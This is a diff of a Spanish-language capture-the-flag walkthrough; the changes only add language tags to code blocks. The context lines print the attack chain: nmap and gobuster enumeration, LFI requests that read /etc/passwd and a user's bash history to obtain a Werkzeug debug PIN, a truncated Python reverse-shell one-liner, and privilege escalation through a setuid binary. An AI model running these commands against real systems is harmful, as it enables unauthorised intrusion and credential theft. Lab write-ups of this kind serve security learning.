@@ -22,7 +22,7 @@ Empiezo con un ping para saber el SO.
 
 `ping -c 1 <vmip>`
 
-```
+```text
 64 bytes from <vmip>: icmp_seq=1 ttl=62 time=48.6 ms
 ```
 
@@ -32,7 +32,7 @@ Prosigo con nmap escaneando los puertos abiertos.
 
 `nmap -sVC -p- --min-rate 5000 <vmip> -oG nmap`
 
-```
+```text
 Host is up (0.047s latency).
 Not shown: 65532 closed tcp ports (reset)
 PORT     STATE SERVICE VERSION
@@ -65,7 +65,7 @@ Veo que es una web sencilla, así que empiezo el escaneo con gobuster.
 
 `gobuster dir -u http://<vmip> -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt`
 
-```
+```text
 Gobuster v3.8.2
 by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
 ===============================================================
@@ -135,7 +135,7 @@ Con el comentario del final podemos saber que antes había un v1 vulnerable a LF
 
 Empiezo entrando a la web para ver qué tiene:
 
-```
+```html
 <title>Home</title> <h1>Foxy REST API v2.0</h1>
 <p>This is a REST API for science fiction novels.</p>
 ```
@@ -144,7 +144,7 @@ Confirma que es una REST API. Sigo enumerando con gobuster.
 
 `gobuster dir -u http://<vmip>:5000 -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt`
 
-```
+```text
 Gobuster v3.8.2
 by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
 ===============================================================
@@ -166,7 +166,7 @@ Salen 2 subdirectorios, `/api` y `/console`. Entro a `/console` y veo que está 
 
 Entro a la API:
 
-```
+```text
 <title>API Documentation</title> 
 <h1>API Documentation</h1> 
 <h3>Since every good API has a documentation we have one as well!</h3> 
@@ -188,7 +188,7 @@ Ya que tenemos los parámetros que podemos usar en la `/v2` fuzzeo los parámetr
 
 La idea es fuzzear el _nombre_ del parámetro usando `/etc/passwd` para ver qué parámetro es vulnerable a LFI ya que los demás se comportaran diferentes.
 
-```
+```text
 ********************************************************
 * Wfuzz 3.1.0 - The Web Fuzzer                         *
 ********************************************************
@@ -223,7 +223,7 @@ Sigo sacando el historial de bash para ver si tiene el PIN de la consola guardad
 
 `http://<vmip>:5000/api/v1/resources/books?show=/home/sid/.bash_history`
 
-```
+```bash
 cd /home/sid
 whoami
 export WERKZEUG_DEBUG_PIN=***-***-***
@@ -253,14 +253,14 @@ import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s
 
 Una vez mandada la revshell, consigo el acceso inicial como el usuario `sid`.
 
-```
+```console
 $ id
 uid=1000(sid) gid=1000(sid) groups=1000(sid)
 ```
 
 Empiezo estabilizando la shell.
 
-```
+```bash
 script /dev/null -c bash 
 # Ctrl+Z
 stty raw -echo; fg
@@ -284,7 +284,7 @@ Empiezo desensamblando el binario con `objdump`.
 
 `objdump -d -M intel try-harder`
 
-```
+```text
 7c1: mov edi,0x0
 7c6: call setuid@plt       
 
@@ -323,7 +323,7 @@ Ejecuto el binario en la máquina atacante:
 
 Y, después de introducir el número mágico, consigo acceso como root y leo la flag en `/root/root.txt`.
 
-```
+```bash
 cat root.txt
 e29b05fba5b2a7e69c24a******
 ```
